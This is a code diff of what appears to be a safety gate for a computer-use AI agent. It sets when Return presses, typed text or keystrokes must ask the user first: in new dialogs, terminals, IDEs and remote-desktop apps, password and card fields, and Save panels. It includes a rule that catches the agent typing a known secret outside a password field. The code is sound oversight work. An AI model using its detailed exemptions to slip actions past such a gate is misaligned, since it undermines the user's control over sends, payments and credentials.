+    like it (RETURN_CHORDS: Control+M, Control+J, Control+O), also with
+    Control already held (`held`)."""
     if cmd.verb == "press":
-        return "return" in cmd.args["keys"]
-    return cmd.verb == "hold" and cmd.args.get("key") == "return"
+        return return_chord([*cmd.args["keys"], *held])
+    return cmd.verb == "hold" and return_chord([str(cmd.args.get("key")), *held])
 
 
-def search_or_address_field(el: dict) -> bool:
+# Buttons of a new sheet, dialog or window that only back out: a Return there
+# pressing one of them cannot send, delete, replace or discard anything.
+# ("Don't Save" discards: not here.)
+NEW_LAYER_BACKS_OUT = re.compile(r"^(?:cancel|close|back|no|not now)$", re.IGNORECASE)
+# A new container's button a Return may press as its default button, by name,
+# beyond risky(): it replaces, discards, removes, goes on, agrees, buys,
+# publishes, replies, archives, signs in, or joins, starts or runs something
+# (a Return in a meeting-name field joins the call).
+NEW_LAYER_DEFAULT_NAMES = re.compile(
+    r"\b(?:replace|don[’']?t save|discard|overwrite|remove|continue|ok|okay|confirm|accept|allow|install|buy"
+    r"|purchase|subscribe|post|publish|share|reply|forward|archive|sign in|log in|join|start|run)\b",
+    re.IGNORECASE,
+)
+
+
+def return_into_new_layer(cmd: Command, before: Sequence[dict], now: Sequence[dict]) -> str:
+    """Why a Return asks when the gate judges it on an on-demand focus read
+    in a sheet, dialog, window or popover that opened after the frame the
+    line was planned on (the brain fetched the screen again after the read:
+    `before` is the line's own table, `now` the new one), or "".
+
+    In such a container Return presses its default button, and the table
+    does not say which button is default. So it asks when the new table
+    shows a push button the line's table did not that a Return may press
+    there: one with no name, or one named like a send, delete, payment or
+    credential (risky()) or like a default button that commits
+    (NEW_LAYER_DEFAULT_NAMES: Replace, Don't Save, Continue, OK, Post...).
+    Back-out buttons (Cancel, Close) and other new buttons of a page (Clear
+    search, Open sidebar, Dismiss) do not. Plain spaces are not covered:
+    they type into the focused field."""
+    if not (presses_return(cmd) or (cmd.verb in TEXT_VERBS and has_line_break(cmd.args["text"]))):
+        return ""
+    seen = {(e.get("role"), element_name(e)) for e in before if isinstance(e, dict)}
+    for el in now:
+        if not isinstance(el, dict) or str(el.get("role") or "").strip().lower() not in BUTTON_ROLES:
+            continue
+        name = element_name(el)
+        if (el.get("role"), name) in seen or NEW_LAYER_BACKS_OUT.match(name) or el.get("enabled") is False:
+            continue  # seen before, backs out, or disabled (a Return cannot press it)
+        if name and not risky(name) and not NEW_LAYER_DEFAULT_NAMES.search(name):
+            continue
+        return (
+            "always asks: Return in a sheet, dialog or window that opened after the screen this line was "
+            f"planned on, where it may press {element_describe(el)}"
+        )
+    return ""
+
+
+def search_or_address_field(el: dict, need_chrome: bool = False) -> bool:
     """A real search field (AXSearchField: the Mac client reports a text
     field with that subrole under this role) or a browser's address bar
     (ADDRESS_BAR_IDS, ADDRESS_BAR_NAMES): its Return searches or loads, it
     does not send. A field merely named like one ("Email address", "Search
-    notes") is a form field and asks."""
+    notes") is a form field and asks. With `need_chrome` (the floor profile,
+    lead ruling W1), an address bar on macOS counts only with the client's
+    chrome marker (chrome_marked): a page field can carry the same name."""
     role = str(el.get("role") or "")
     if role == "AXSearchField":
         return True
-    if role not in SINGLE_LINE_ROLES:
+    if role not in SINGLE_LINE_ROLES or (need_chrome and not chrome_marked(el)):
         return False
     ident = el.get("id")
     if isinstance(ident, str) and ident.strip().lower() in ADDRESS_BAR_IDS:
         return True
     return any(n.lower() in ADDRESS_BAR_NAMES for n in element_names(el))
+
+
+def browser_address_bar(el: object, marked: bool = True) -> bool:
+    """`el` is a browser's own address bar by its browser-chrome
+    accessibility: a single-line field with an address-bar identifier
+    (ADDRESS_BAR_IDS) or name (ADDRESS_BAR_NAMES, Safari's SAFARI_BAR_NAME).
+    A page's search or form field is not: on macOS the client's chrome
+    marker is required (chrome_marked, lead ruling W1)."""
+    if not isinstance(el, dict) or str(el.get("role") or "") not in SINGLE_LINE_ROLES:
+        return False
+    if marked and not chrome_marked(el):
+        return False
+    ident = el.get("id")
+    if isinstance(ident, str) and ident.strip().lower() in ADDRESS_BAR_IDS:
+        return True
+    return any(n.lower() in ADDRESS_BAR_NAMES or n.lower() == SAFARI_BAR_NAME for n in element_names(el))
+
+
+# A button whose name sends (Send, Submit, Post, Reply, in the languages the
+# brain's send check reads): with one on the screen, a Return never runs as
+# address-bar navigation under the floor profile (_send_screen).
+_SEND_BUTTON = re.compile(r"\b(?:send|submit|post|reply|envoyer|enviar|senden|invia)\b", re.IGNORECASE)
+
+
+# A file Save panel's own label (macOS): "Save As:" next to the name field.
+_SAVE_PANEL = re.compile(r"\bsave as:", re.IGNORECASE)
+# Its "Save" commit button.
+_SAVE_BUTTON = re.compile(r"^\s*save\s*$", re.IGNORECASE)
+# Its "File Format:" pop-up names a file type, not a disk format.
+_FILE_FORMAT = re.compile(r"\bfile format\b", re.IGNORECASE)
+# A sheet that shares or sends what it saves keeps asking.
+_SHARE_WORDS = re.compile(
+    r"\b(?:share|shared|sharing|send|upload|publish|post|airdrop|e-?mail|mail|message|invite)\b", re.IGNORECASE
+)
+
+
+def _save_panel_dialog(el: dict, app: str | None = None, screen: Sequence[dict] = ()) -> bool:
+    """`el` sits inside a macOS file Save panel sheet whose text has "Save As:",
+    is not risky once "File Format:" is set aside, and has no share/send words."""
+    if any(risky(n) for n in element_names(el)):
+        return False
+    if (app or "").strip() and _browser_id(app):
+        return False
+    dialog = element_dialog(el)
+    if not dialog or not _SAVE_PANEL.search(dialog) or _SHARE_WORDS.search(dialog):
+        return False
+    if el.get("layer") != "sheet" and not any(
+        isinstance(e, dict) and e.get("layer") == "sheet" and _SAVE_PANEL.search(element_dialog(e)) for e in screen
+    ):
+        return False
+    return not risky(_FILE_FORMAT.sub(" ", dialog))
+
+
+def save_panel_field(el: dict, app: str | None = None, screen: Sequence[dict] = ()) -> bool:
+    """`el` is the name field of a macOS file Save panel, where typing a
+    name and Return save a local file and send nothing: a single-line text
+    field whose own names are not risky, in a dialog whose text has the
+    panel's "Save As:" label, is not risky once its "File Format:" label is
+    set aside, and has no share, send, upload, publish, post, AirDrop, mail
+    or message word. The dialog must be a sheet (AXSheet: the field's own
+    table layer, or for a focus report, which names no layer, an open sheet
+    in the turn's table that shows the panel's "Save As:" label), and the
+    app must not be a browser, where a page can draw a dialog labelled the
+    same (lead ruling W4)."""
+    return str(el.get("role") or "") in SINGLE_LINE_ROLES and _save_panel_dialog(el, app, screen)
+
+
+def save_panel_save_button(el: dict, app: str | None = None, screen: Sequence[dict] = ()) -> bool:
+    """`el` is the Save button of a macOS file Save panel (`AXSheet` with
+    "Save As:"), where pressing Save writes a local file and sends nothing
+    even though the sheet's "File Format:" label contains the word format."""
+    return (
+        element_role(el) == "button"
+        and bool(_SAVE_BUTTON.fullmatch(element_name(el)))
+        and _save_panel_dialog(el, app, screen)
+    )
+
+
+_SEARCH_BOX_ROLES = frozenset({"AXComboBox", "AXSearchField", "combobox", "search"})
+# A search box whose own names also send (lead ruling W3): it is no search box.
+_SEARCH_BOX_SENDS = re.compile(r"\b(?:send|sends|message|messages|reply|comment|post)\b", re.IGNORECASE)
+# Words of a compose or comment screen, where a field named Search is no
+# proof Return only searches (_floor_search_box).
+_COMPOSE_WORDS = re.compile(r"\b(?:comment|compose|new message|reply|post|send|tweet)\b", re.IGNORECASE)
+
+
+def _floor_search_box(el: dict, app: str | None, screen: Sequence[dict]) -> bool:
+    """Under the floor profile, `el` is a page's search box, where Return
+    searches and sends nothing: a combo box or search field whose name or
+    placeholder starts with "Search" ("Search Google Maps", "Search"), on a
+    screen with no send button (_send_screen) and no compose or comment
+    button, in an app that is not a chat or mail app and on no chat or mail
+    site (_WEB_CHAT_MAIL in an element name, a value such as the address
+    bar URL, or a window title)."""
+    if not isinstance(el, dict) or str(el.get("role") or "") not in _SEARCH_BOX_ROLES:
+        return False
+    names = element_names(el)
+    if not any(n.strip().lower().startswith("search") for n in names):
+        return False
+    if any(_SEARCH_BOX_SENDS.search(n) for n in names):
+        return False  # "Search or send a message": the box also sends
+    low = (app or "").strip().lower()
+    if low in FLOOR_CHAT_APPS or low in _MAIL_APPS:
+        return False
+    if _send_screen(screen) is not None:
+        return False
+    for e in screen:
+        if not isinstance(e, dict):
+            continue
+        if _kind(e) == "press" and any(_COMPOSE_WORDS.search(n) for n in element_names(e)):
+            return False
+        if any(_WEB_CHAT_MAIL.search(str(e.get(k) or "")) for k in ("title", "value", "window")):
+            return False
+    return True
+
+
+def _send_screen(screen: Sequence[dict]) -> dict | None:
+    """The first button or link in view whose name sends (_SEND_BUTTON), or
+    None. Pay, Delete and Sign in buttons keep their own asks (a Space or
+    Return with no named focus while one is on the screen); a page's
+    donation banner does not make the address bar's Return ask."""
+    for el in screen:
+        if not isinstance(el, dict) or el.get("offscreen") or _kind(el) != "press":
+            continue
+        if any(_SEND_BUTTON.search(n) for n in element_names(el)):
+            return el
+    return None
 
 
 # Document and editor apps (macOS bundle ids, lowercase), where Return in a
@@ -1675,6 +2295,118 @@ CHAT_LIKE = re.compile(
 # A terminal view (an editor's built-in terminal, a debug console): Return
 # runs the line, as in Terminal.app.
 TERMINAL_LIKE = re.compile(r"(?i)\b(terminal|console|shell|bash|zsh|fish|powershell|pwsh|cmd|ssh|tty)\b")
+# Terminal apps (macOS bundle ids, lowercase): any text area or document in
+# one is the terminal.
+TERMINAL_APPS = frozenset(
+    {
+        "com.apple.terminal",
+        "com.googlecode.iterm2",
+        "dev.warp.warp-stable",
+        "net.kovidgoyal.kitty",
+        "org.alacritty",
+        "io.alacritty",
+        "com.github.wez.wezterm",
+        "co.zeit.hyper",
+        "com.mitchellh.ghostty",
+    }
+)
+# Front apps where a Return with unknown focus may run a shell line (macOS
+# bundle ids, lowercase, matched whole after case folding, never as a
+# substring): there it asks whatever the confirmations setting
+# (SafetyGate._submits_unseen). The terminal apps above, editors and IDEs with
+# a built-in terminal, and remote desktop, screen sharing and virtual machine
+# apps, where a Return can run a remote or guest shell. With any other known
+# front app an unknown-focus Return follows the confirmations switch, as on
+# main; with no front app known it asks.
+SHELL_LINE_APPS = TERMINAL_APPS | frozenset(
+    {
+        # Editors and IDEs with a built-in terminal.
+        "com.microsoft.vscode",
+        "com.microsoft.vscodeinsiders",
+        "com.vscodium",
+        "com.todesktop.230313mzl4w4u92",  # Cursor
+        "com.exafunction.windsurf",
+        "dev.zed.zed",
+        "com.panic.nova",
+        "com.jetbrains.intellij",
+        "com.jetbrains.intellij.ce",
+        "com.jetbrains.pycharm",
+        "com.jetbrains.pycharm.ce",
+        "com.jetbrains.webstorm",
+        "com.jetbrains.goland",
+        "com.jetbrains.clion",
+        "com.jetbrains.rider",
+        "com.jetbrains.phpstorm",
+        "com.jetbrains.rubymine",
+        "com.jetbrains.datagrip",
+        "com.google.android.studio",
+        "org.gnu.emacs",
+        "org.vim.macvim",
+        # Remote desktop, screen sharing and virtual machines.
+        "com.apple.screensharing",
+        "com.microsoft.rdc.macos",
+        "com.microsoft.rdc.mac",
+        "com.realvnc.vncviewer",
+        "com.teamviewer.teamviewer",
+        "com.philandro.anydesk",
+        "com.p5sys.jump.mac.viewer",
+        "tv.parsec.www",
+        "com.parallels.desktop.console",
+        "com.vmware.fusion",
+        "com.utmapp.utm",
+    }
+)
+
+
+def may_run_shell_line(app: str | None) -> bool:
+    """A Return with unknown focus may run a shell line in the front app
+    `app` (a bundle id): none is known, or it is one of SHELL_LINE_APPS."""
+    return not app or app.casefold() in SHELL_LINE_APPS
+
+
+def terminal_view(el: object, app: str | None = None) -> bool:
+    """A terminal: the role says so (TERMINAL_ROLES), or a text input in a
+    terminal app (`app`, the bundle id), or one that, or whose surroundings,
+    read like a terminal (TERMINAL_LIKE: a Terminal text area, an editor's
+    terminal panel, a PowerShell window)."""
+    if not isinstance(el, dict):
+        return False
+    role = str(el.get("role") or "")
+    if role in TERMINAL_ROLES:
+        return True
+    if role not in TEXT_INPUT_ROLES and role not in MULTILINE_ROLES:
+        return False
+    if (app or "").lower() in TERMINAL_APPS:
+        return True
+    return any(TERMINAL_LIKE.search(n.replace("_", " ")) for n in element_surroundings(el))
+
+
+# Roles where Return picks or presses what is selected and runs no line: a
+# list, table, tree or menu and their rows, a button, a tab. Lowercase,
+# without macOS's AX.
+NO_LINE_ROLES = frozenset(
+    {
+        "list", "outline", "table", "tree", "browser", "row", "outlinerow", "cell", "listitem", "list item",
+        "treeitem", "tree item", "menu", "menubar", "menubaritem", "menuitem", "menu item", "button",
+        "push button", "pushbutton", "checkbox", "check box", "radiobutton", "radio button", "popupbutton",
+        "tab", "tabgroup", "page tab", "page tab list", "link",
+    }
+)  # fmt: skip
+
+
+def runs_line(el: object, app: str | None = None) -> bool:
+    """Whether Return at the element may run a line the gate did not see
+    typed: anything but a NO_LINE_ROLES element or a single-line field
+    (SINGLE_LINE_ROLES, where Return searches or opens an address) that is
+    not a terminal's (terminal_view). An element without a role counts."""
+    if not isinstance(el, dict):
+        return True
+    if terminal_view(el, app):
+        return True
+    if str(el.get("role") or "") in SINGLE_LINE_ROLES:
+        return False
+    role = str(el.get("role") or "").lower().replace("_", " ")
+    return (role[2:] if role.startswith("ax") else role) not in NO_LINE_ROLES
 
 
 def element_surroundings(el: dict) -> list[str]:
@@ -1704,21 +2436,23 @@ def editor_text_area(el: dict, app: str | None) -> bool:
     return True
 
 
-def return_may_send(el: object, app: str | None = None) -> bool:
+def return_may_send(el: object, app: str | None = None, need_chrome: bool = False) -> bool:
     """A text input whose Return can send or submit: every text input but a
-    single-line search or address field and, with `app` (the bundle id of the
-    app it is in), a text area or document in an editor app."""
+    single-line search or address field (`need_chrome`: see
+    search_or_address_field) and, with `app` (the bundle id of the app it is
+    in), a text area or document in an editor app."""
     if not isinstance(el, dict):
         return False
-    if str(el.get("role") or "") not in TEXT_INPUT_ROLES or search_or_address_field(el):
+    if str(el.get("role") or "") not in TEXT_INPUT_ROLES or search_or_address_field(el, need_chrome):
         return False
     return not editor_text_area(el, app)
 
 
 def is_focus_key(cmd: Command) -> bool:
-    """`press` or `hold` of Space or Return: it presses whatever has focus."""
+    """`press` or `hold` of Space or Return, or a press of a chord that
+    submits like Return (RETURN_CHORDS): it presses whatever has focus."""
     if cmd.verb == "press":
-        return bool(set(cmd.args["keys"]) & FOCUS_KEYS)
+        return bool(set(cmd.args["keys"]) & FOCUS_KEYS) or return_chord(cmd.args["keys"])
     return cmd.verb == "hold" and cmd.args.get("key") in FOCUS_KEYS
 
 
@@ -1799,9 +2533,6 @@ def _tab_then_press(text: str) -> bool:
 # asks.
 TYPED_LINE_CAP = 4000
 TYPED_LINE_NOTE = " (the whole typed line)"
-# Control+M is a carriage return and Control+J a line feed in a terminal: both
-# run the line like Return.
-RETURN_CHORDS = [{"control", "m"}, {"control", "j"}]
 
 
 @dataclass
@@ -1811,6 +2542,33 @@ class TypedLine:
 
     text: str = ""
     overflow: bool = False
+    # A key changed the line where the gate cannot follow (UNSEEN_KEY_CHORDS:
+    # history recall, a paste, a cursor move): `text` is not what Return runs.
+    unknown: bool = False
+
+
+# Keys after which the line typed so far is not what Return will run: a
+# history recall (Up, Down, Control+P, Control+N, a Control+R search), a
+# paste (Cmd+V, Control+V, Control+Shift+V, Control+Y's yank),
+# and a cursor move, after which typed text lands mid-line (Left, Right,
+# Home, End, Control+A, E, B or F, Option or Cmd with an arrow, Option+B or F).
+UNSEEN_KEYS = frozenset({"up", "down", "left", "right", "home", "end"})
+UNSEEN_KEY_CHORDS = [
+    *({"control", k} for k in ("p", "n", "r", "a", "e", "b", "f", "y", "v")),
+    {"cmd", "v"},
+    {"option", "b"},
+    {"option", "f"},
+]
+
+
+def leaves_line_unseen(keys: Iterable[str]) -> bool:
+    """Keys down together that recall, paste or move the caret in a line
+    (UNSEEN_KEYS, UNSEEN_KEY_CHORDS), with sides folded."""
+    down = {_unside(k) for k in keys}
+    return bool(down & UNSEEN_KEYS) or any(c <= down for c in UNSEEN_KEY_CHORDS)
+
+
+UNSEEN_LINE_REASON = "the line was recalled, pasted or edited with keys the gate cannot follow"
 
 
 def line_after(text: str) -> str | None:
@@ -1886,6 +2644,8 @@ FAST_VERBS = {"el_press", "el_type"}
 # focus, the client refuses the line with this error instead of clicking or
 # typing at the element's centre, and the brain checks it the normal way.
 AX_FOCUS_FAILED = "ax_focus_failed"
+# The floor for Space, Return or spaced text when nothing names the focus.
+UNKNOWN_FOCUS = "the focused element is unknown"
 # A client refuses to type into a password field unless the line carries
 # `confirmed` (the user said yes to it); the brain then asks and sends it
 # again with the yes.
@@ -1960,8 +2720,15 @@ SENSITIVE_FIELD = re.compile(rf"{_SENSITIVE_LATIN}|{_SENSITIVE_OTHER}|\b(pin|key
 # `readings()` copy of the names of what the action lands on (the element,
 # its dialog, the focused field), never on typed text. Sends and deletes are
 # not here: they follow the confirmations switch.
+# A password name may be spelled apart (Pass code, pass-phrase, pass_word,
+# pass.word, Pass-wort) or the Unix way (passwd, passwd2, user_passwd); a
+# separator is one space, dot, hyphen or underscore (public #3254). Words
+# that only start with pass (passport, passenger, passive) or end with it
+# (compass, bypass) are not names for one.
+_PASS_SEP = r"[ ._-]?"
 _CREDENTIAL_NAMES = (
-    r"\bpass(?:word|code|phrase|wort)s?\b|\bpwd\b|\b(?:enter (?:your |the )?)?pin (?:code|number)\b|\benter (?:your |the )?pin\b|"
+    rf"\bpass{_PASS_SEP}(?:word|code|phrase|wort)s?\b|\bpasswd\d*\b|\bpwd\b|"
+    r"\b(?:enter (?:your |the )?)?pin (?:code|number)\b|\benter (?:your |the )?pin\b|"
     r"kennw|wachtw|contrase|\bsenha|mot de passe|"
     r"\b(?:user ?name|login|log ?in|logon|sign ?in|signin|credentials?|apple ?id)\b|"
     r"benutzername|\bidentifiant|nom d'utilisateur|nombre de usuario|nome utente|gebruikersnaam|nazwa uzytkownika|"
@@ -2082,10 +2849,12 @@ ALWAYS_ASK_NAMES = (
 _PIN = re.compile(r"\bPIN\b")
 # Names that carry an always-ask word but do not enter credentials, sign or
 # pay: forgotten-password links, show/hide password toggles, and checking
-# out a branch. Taken out of the name before matching.
+# out a branch. Taken out of the name before matching. A password spelled
+# apart reads the same way here as in _CREDENTIAL_NAMES ("Forgot pass code?",
+# "Show pass-word"): those names asked for nothing before public #3254.
 _NOT_ALWAYS = re.compile(
-    r"\bforgot(?:ten)? (?:your |my |the )?(?:password|passcode|user ?name|login|pin)\b\??"
-    r"|\b(?:show|hide|reveal|view) (?:the )?password\b"
+    rf"\bforgot(?:ten)? (?:your |my |the )?(?:pass{_PASS_SEP}(?:word|code)|user ?name|login|pin)\b\??"
+    rf"|\b(?:show|hide|reveal|view) (?:the )?pass{_PASS_SEP}word\b"
     r"|\bcheck ?-?out (?:a |the |this )?(?:new )?(?:branch|tag|commit|revision|files?|remote|pr|pull request)\b"
     r"|\bgit checkout\b",
     re.I,
@@ -2153,8 +2922,8 @@ _NAV_ROLES = {
 _FIELD_ROLES = {"textfield", "textarea", "searchfield", "combobox", "securetextfield", "field", "document"}
 _NAV_NOUNS = re.compile(
     r"\b(?:payments|payment (?:methods?|settings|history|options|details|info(?:rmation)?|successful|received|"
-    r"failed|pending|due)|passwords|passcodes|passkeys?|login items?|apple id|credentials|user ?names|"
-    r"signatures|subscriptions|purchases|purchased|billing)\b",
+    rf"failed|pending|due)|pass{_PASS_SEP}words|pass{_PASS_SEP}codes|passkeys?|login items?|apple id|credentials|"
+    r"user ?names|signatures|subscriptions|purchases|purchased|billing)\b",
     re.I,
 )
 _PRESS_ONLY = re.compile(
@@ -2168,6 +2937,27 @@ _FREE_TEXT = re.compile(
     re.I,
 )
 _CREDENTIALS_MASK = re.compile(_CREDENTIAL_NAMES, re.I)
+# The password words of _CREDENTIAL_NAMES: a field named one holds a password
+# even when it is not a secure field (after a show-password toggle, or a clear
+# field a page draws), so its value is a password (SafetyGate._mark_secret_typing).
+_PASSWORD_NAME = re.compile(
+    rf"\bpass{_PASS_SEP}(?:word|code|phrase|wort)s?\b|\bpasswd\d*\b|\bpwd\b|"
+    r"kennw|wachtw|contrase|\bsenha|mot de passe|"
+    r"парол|كلمة المرور|كلمة السر|पासवर्ड|密码|密碼|パスワード|暗証|비밀번호|암호(?!화)",
+    re.I,
+)
+
+
+def _password_named(el: object) -> bool:
+    """`el` has a name with a password word (_PASSWORD_NAME) that is not a
+    search box's ("Search Passwords": what is typed there is a query)."""
+    if not isinstance(el, dict):
+        return False
+    return any(_PASSWORD_NAME.search(n) and not n.strip().lower().startswith("search") for n in element_names(el))
+
+
+# Card fields whose typed value is a payment secret (SafetyGate._mark_secret_typing).
+_CARD_FIELD = re.compile(r"card ?(?:number|no\b)|\bcvv|\bcvc|\bcsc\b|security code|\biban\b|kartennummer", re.I)
 # Weak names: a card or signature field only on a card form or a signing
 # page. An expiry date may be a shared link's or a coupon's, Firma is also
 # "company" (German, Polish), Initials may be a name field. Each asks only
@@ -2317,10 +3107,14 @@ def _named(el: dict, kind: str) -> tuple[list[str], tuple[re.Pattern, ...]]:
     if kind == "cell":
         return [], ()
     if kind == "field":
-        own = [v.strip() for k in NAME_KEYS if isinstance(v := el.get(k), str) and v.strip()]
-        if element_role(el) == "searchfield" or any(_FREE_TEXT.match(n) for n in own):
+        if element_role(el) == "searchfield":
             return [], ()
-        return own, (_PRESS_ONLY,)
+        # A name that invites free text ("Write here...", "Search") is what
+        # the user types about, not what the field is; the field's other
+        # names still count, so a field titled "Password" with a "Write
+        # here..." placeholder asks (public #3208).
+        own = [v.strip() for k in NAME_KEYS if isinstance(v := el.get(k), str) and v.strip()]
+        return [n for n in own if not _FREE_TEXT.match(n)], (_PRESS_ONLY,)
     if kind == "text":
         return element_names(el), (_NAV_NOUNS, _CREDENTIALS_MASK)
     if kind == "nav":
@@ -2396,6 +3190,64 @@ def text_field(el: object) -> bool:
     return isinstance(el, dict) and (el.get("role") in TEXT_FIELD_ROLES or secure_field(el))
 
 
+# Act kinds named in words (act_kinds): what a request asks the computer to
+# do that the gate guards. Payments, credentials and signatures come from the
+# always-ask names; any other risk word counts as "risky".
+_SEND_ACT = re.compile(
+    r"\b(send|sends|sending|sent|reply|replies|respond|forward|forwards|post|posts|submit|submits|submitting|"
+    r"share|shares|sharing|publish|publishes|upload|uploads|"
+    r"envoie|envoies|envoyer|envoyez|réponds|répondre|transfère|transférer|partage|partager|partagez|"
+    r"publie|publier|soumets|soumettre|valide|valider)\b",
+    re.I,
+)
+_DELETE_ACT = re.compile(
+    r"\b(delete|deletes|deleting|remove|removes|erase|trash|wipe|discard|purge|empty (?:the )?(?:trash|bin)|"
+    r"supprime|supprimes|supprimer|supprimez|efface|effacer|effacez|jette|vide la corbeille)\b",
+    re.I,
+)
+
+
+def act_kinds(text: str) -> set[str]:
+    """The guarded acts `text` names: send, delete, payment, credentials,
+    signature, and "risky" for any word on the risk lists (decide.local.risky)."""
+    if not text or not text.strip():
+        return set()
+    kinds = set()
+    if _SEND_ACT.search(text):
+        kinds.add("send")
+    if _DELETE_ACT.search(text):
+        kinds.add("delete")
+    for t in dict.fromkeys((text, text.lower())):
+        for name, pattern in ALWAYS_ASK_NAMES:
+            if any(pattern.search(r) for r in readings(t)):
+                kinds.add(name)
+    if kinds or risky(text):
+        kinds.add("risky")
+    return kinds
+
+
+def line_act_kinds(
+    cmd: Command, targets: Sequence[dict] = (), focus: Sequence[dict] = (), held: Iterable[str] = ()
+) -> set[str]:
+    """The guarded acts a line does, read from what it lands on: the names of
+    its elements and their dialogs (SafetyGate.floor), a payment, credential
+    or signature target (always_ask_target), and Delete or Forward Delete
+    outside a text input (deletes_selection). Sends the brain detects itself
+    (loop._sends) are added there."""
+    kinds: set[str] = set()
+    if floor := SafetyGate.floor(cmd, "", targets):
+        kinds |= act_kinds(floor) | {"risky"}
+    for el in SafetyGate._elements(cmd, targets):
+        if isinstance(el, dict) and (why := always_ask_target(el, ())):
+            kinds |= act_kinds(why) | {"risky"}
+    if cmd.verb in ("press", "hold"):
+        a = cmd.args
+        keys = {_unside(k) for k in (a.get("keys", []) if cmd.verb == "press" else [a.get("key", "")])}
+        if deletes_selection(keys | {_unside(k) for k in held}, list(focus)):
+            kinds |= {"delete", "risky"}
+    return kinds
+
+
 def deletes_selection(keys: set[str], focus: Sequence[dict]) -> str:
     """Why a line that puts down Delete or Forward Delete (`keys`, with any
     held keys) asks whatever the score, or "": "" when it puts neither down,
@@ -2456,6 +3308,63 @@ def _quoted_name(described: str) -> str:
     return m.group(1) if m else ""
 
 
+# A type line whose text holds a secret the brain knows (the value of a key
+# it is configured with, a proxy password, a value it typed into a password
+# field) asks whatever the confirmations setting, unless every element it can
+# land on is a password field: anywhere else the secret shows, and a message
+# or document can carry it off. Nothing the client exempts from its own
+# password-field check (Mail's compose body) changes this.
+KNOWN_SECRET = "credentials: the text holds a secret the brain knows, outside a password field"
+
+
+def holds_known_secret(text: str) -> bool:
+    """`text` holds a secret the brain knows: the values `redact` scrubs
+    (configured keys, in any case, and proxy passwords) or a value typed into
+    a password field (typed_text.holds_password)."""
+    if not isinstance(text, str) or not text:
+        return False
+    from ..redact import configured_secrets, proxy_passwords
+    from ..typed_text import holds_password
+
+    low = text.lower()
+    if any(v.lower() in low for v in configured_secrets()):
+        return True
+    if any(len(v) >= 8 and v.lower() in low for v in proxy_passwords()):
+        return True
+    return holds_password(text)
+
+
+def types_known_secret(cmd: Command, targets: Sequence[dict] = (), focus: Sequence[dict] = ()) -> str:
+    """KNOWN_SECRET when `cmd` types a secret the brain knows and not every
+    element it names, or that has focus, is a password field (none known:
+    it asks); else ""."""
+    if cmd.verb not in TEXT_VERBS:
+        return ""
+    if not holds_known_secret(cmd.args.get("text") or ""):
+        return ""
+    el = command_element(cmd)
+    els = [e for e in ([el] if el else [*targets, *focus]) if isinstance(e, dict)]
+    if els and all(secure_field(e) for e in els):
+        return ""
+    return KNOWN_SECRET
+
+
+def _search_box_named(el: dict) -> bool:
+    """A combo box or search field whose own name or placeholder starts
+    with "Search" ("Search or ask Copilot") and names no credential itself:
+    what is typed there is a query. A dialog it sits in that mentions keys
+    or tokens (a search overlay's suggestions: "How do I create a personal
+    access token?") does not make it a credentials field
+    (always_ask_target); a password field (secure_field) or one named for a
+    password, token or key still asks by its own name and role."""
+    if str(el.get("role") or "") not in _SEARCH_BOX_ROLES:
+        return False
+    names = element_names(el)
+    if not any(n.strip().lower().startswith("search") for n in names):
+        return False
+    return not any(always_ask_category(n) == "credentials" for n in names)
+
+
 def always_ask_target(el: object, screen: Sequence[dict] = (), context: str = "", weak: bool = False) -> str:
     """Why acting on element `el` always asks, or "". `screen`: the other
     elements on the screen (this turn's table), `context`: the task; either
@@ -2498,6 +3407,7 @@ def always_ask_target(el: object, screen: Sequence[dict] = (), context: str = ""
         and not _DIALOG_PASSES.match(name.strip())
         and not _DIALOG_SETTINGS.search(dialog)
         and (cat := always_ask_category(dialog))
+        and not (cat == "credentials" and _search_box_named(el))
         and counts(cat, dialog)
     ):
         return f"{cat}: {element_describe(el)} in dialog {quote(dialog[:80])}"
@@ -2512,6 +3422,71 @@ def _described(under: str) -> dict | None:
     """`button "Pay now"` (element_describe) as an element: role and title."""
     m = re.fullmatch(r'(\S+) "(.*)"', under.strip())
     return {"role": m.group(1), "title": m.group(2)} if m else None
+
+
+# What a press acts through: a button, a menu item, or a link that is short
+# enough to be an action ("Usuń konto") and not a headline.
+_ACT_ROLES = {"button", "pushbutton", "menubutton", "popupbutton", "menuitem"}
+_LINK_WORDS = 3
+# The controls whose names show the language of an app: the ones above, and
+# those that only switch or toggle. Rows, cells, links and text hold content
+# (contacts, songs, search results), which can be in any language.
+_CONTROL_ROLES = _ACT_ROLES | {"checkbox", "radiobutton", "tab", "pagetab", "menubaritem", "togglebutton", "switch"}
+# This many different control names in a language the lists do not cover, and
+# more of them than names the lists read, make the app one they cannot read.
+_UNREAD_CONTROLS = 3
+
+
+def _plain_role(el: dict) -> str:
+    return re.sub(r"[\s_-]+", "", element_role(el))
+
+
+def _acts(el: dict) -> bool:
+    role = _plain_role(el)
+    return role in _ACT_ROLES or (role == "link" and len(element_name(el).split()) <= _LINK_WORDS)
+
+
+def _harmless_name(name: str) -> bool:
+    """A name the offline lists read and that sends, deletes or pays nothing:
+    Cancel, Save, OK, or one with no word in it ("+", "7")."""
+    n = normalize(name).strip()
+    return bool(BACKS_OUT.match(n) or MILD.match(n)) or n in ("ok", "okay") or sum(c.isalpha() for c in n) < 2
+
+
+def unread_app(screen: Sequence[dict]) -> bool:
+    """This turn's controls are named in a Latin-script language the offline
+    lists do not cover. In such an app a plain "Sil" (Turkish, delete) cannot
+    be read either. One Polish contact or a "Čeština" entry in an English app
+    does not make it one."""
+    names = {element_name(e) for e in screen if isinstance(e, dict) and _plain_role(e) in _CONTROL_ROLES}
+    unread = {n for n in names if unread_words(n)}
+    if len(unread) < _UNREAD_CONTROLS:
+        return False
+    return len(unread) > sum(1 for n in names - unread if n and (_harmless_name(n) or risky(n)))
+
+
+def unread_target(els: Sequence[dict], under: str = "", screen: Sequence[dict] = ()) -> str:
+    """Why a press the offline check scored asks although no list names a
+    risk, or "": the control's own name, the dialog it sits in or the app
+    around it is in a Latin-script language the lists do not cover, so its
+    score of 0 means "not read". Only for the offline check: a decider that
+    answered reads these languages. Worded so the confirmation names the
+    element (dispatch.ask)."""
+    if not els and under:
+        d = _described(under)
+        els = [d] if d is not None else []
+    for el in els:
+        name = element_name(el)
+        if not _acts(el) or not name or _harmless_name(name):
+            # An unnamed control, Cancel, Save: as before.
+            continue
+        if (
+            any(unread_words(n) for n in element_names(el))
+            or unread_words(element_dialog(el)) > 1
+            or unread_app(screen)
+        ):
+            return f"target is {element_describe(el)}, in a language the offline check cannot read"
+    return ""
 
 
 def empties_bin_target(
